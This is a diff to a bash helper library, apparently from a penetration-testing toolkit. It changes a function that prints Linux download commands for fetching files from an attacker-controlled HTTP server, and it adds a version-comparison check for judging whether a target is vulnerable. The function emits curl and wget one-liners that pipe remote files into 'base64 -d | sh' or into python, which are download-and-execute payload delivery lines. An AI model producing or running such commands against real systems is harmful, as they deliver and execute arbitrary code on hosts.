@@ -249,21 +249,31 @@ generate_linux_download() {
         echo "HTTP IP or port is not set."
         return 1
     fi
-    if [[ $input_file == *.b64 ]]; then
-        echo "curl http://$http_ip:$http_port/$input_file | base64 -d | sh"
-        echo "wget http://$http_ip:$http_port/$input_file -qO- | base64 -d | sh"
-        return 0
-    fi
     local output_option=""
     output_option="-O \"$output_file\""  
     if [[ -z $download_method ]]; then
         download_method="wget,curl"
     fi
+    if [[ -z $python_version ]]; then
+        python_version="3"
+    fi
     if [[ $download_method == *"wget"* ]]; then
-        echo "wget http://$http_ip:$http_port/$input_file $output_option"
+        if [[ $input_file == *.b64 ]]; then
+            echo "wget http://$http_ip:$http_port/$input_file -qO- | base64 -d | sh"
+        elif [[ $input_file == *.py ]]; then
+            echo "wget http://$http_ip:$http_port/$input_file -qO- | python$python_version"
+        else
+            echo "wget http://$http_ip:$http_port/$input_file $output_option"
+        fi
     fi
     if [[ $download_method == *"curl"* ]]; then
-        echo "curl http://$http_ip:$http_port/$input_file -o \"$output_file\""
+        if [[ $input_file == *.b64 ]]; then
+            echo "curl http://$http_ip:$http_port/$input_file | base64 -d | sh"
+        elif [[ $input_file == *.py ]]; then
+            echo "curl http://$http_ip:$http_port/$input_file | python$python_version"
+        else
+            echo "curl http://$http_ip:$http_port/$input_file -o \"$output_file\""
+        fi
     fi
 
 }
@@ -365,10 +375,14 @@ download_git_genericzip() {
     if [[ -z $zip_name ]]; then
         zip_name="$(basename "$url")"
     fi
+    if [[ -z $git_repository_name ]]; then
+        git_repository_name="$(echo $url | grep -oP 'https://github.com/[^/]+/\K[^/]+')"
+        echo "Git repository name: $git_repository_name"
+    fi
     if [[ ! -d "$dir_name" ]]; then
         wget -q -O "$zip_name" $url
         unzip -q "$zip_name"
-        mv "$dir_name-$(basename "$zip_name" .zip)" "$dir_name"
+        mv "$git_repository_name-$(basename "$zip_name" .zip)" "$dir_name"
         rm "$zip_name"
     fi    
 }
@@ -408,4 +422,68 @@ get_random() {
         echo $RANDOM > random.txt
     fi
     cat random.txt
+}
+
+check_version() {
+    local version="$1"
+    local expected_version="$2"
+    if [[ -z "$version" ]]; then
+        echo "Version is not set"
+        return 1
+    fi
+    if [[ -z "$expected_version" ]]; then
+        echo "Expected version is not set"
+        return 1
+    fi
+    local expected_version_parts=(${expected_version//./ })
+    local count=0
+    for version_part in ${version//./ }; do
+        count=$((count+1))
+        local expected_version_part=${expected_version_parts[$((count-1))]}
+        echo "Version part $count: $version_part (expected: $expected_version_part)"
+        if [[ $count -eq 1 ]]; then
+            if [[ $version_part -lt $expected_version_part ]]; then 
+                echo "Version major part is less than $expected_version_part"
+                break
+            elif [[ $version_part -eq $expected_version_part ]]; then
+                echo "Version major part is $expected_version_part, continue checking minor and patch versions"
+            else
+                echo "Version major part is greater than $expected_version_part, not vulnerable"
+                return 1            
+            fi
+        elif [[ $count -eq 2 ]]; then
+            if [[ $version_part -lt $expected_version_part ]]; then
+                echo "Version minor part is less than $expected_version_part, vulnerable"
+                break
+            elif [[ $version_part -eq $expected_version_part ]]; then
+                echo "Version minor part is $expected_version_part, continue checking patch version"
+            else
+                echo "Version minor part is $expected_version_part or greater, not vulnerable"
+                return 1
+            fi
+        elif [[ $count -eq 3 ]]; then
+            if [[ $version_part -lt $expected_version_part ]]; then
+                echo "Version patch part is less than $expected_version_part, vulnerable"
+                break
+            elif [[ $version_part -eq $expected_version_part ]]; then
+                echo "Version patch part is $expected_version_part, continue checking"
+            else
+                echo "Version patch part is greater than $expected_version_part, not vulnerable"
+                return 1
+            fi
+        elif [[ $count -eq 4 ]]; then
+            if [[ $version_part -lt $expected_version_part ]]; then
+                echo "Version hotfix part is less than $expected_version_part, vulnerable"
+                break
+            else
+                echo "Version hotfix part is $expected_version_part or greater, not vulnerable"
+                return 1
+            fi
+        fi
+    done
+    return 0
+}
+
+is_version_vulnerable() {
+    check_version "$1" "$2"
 }
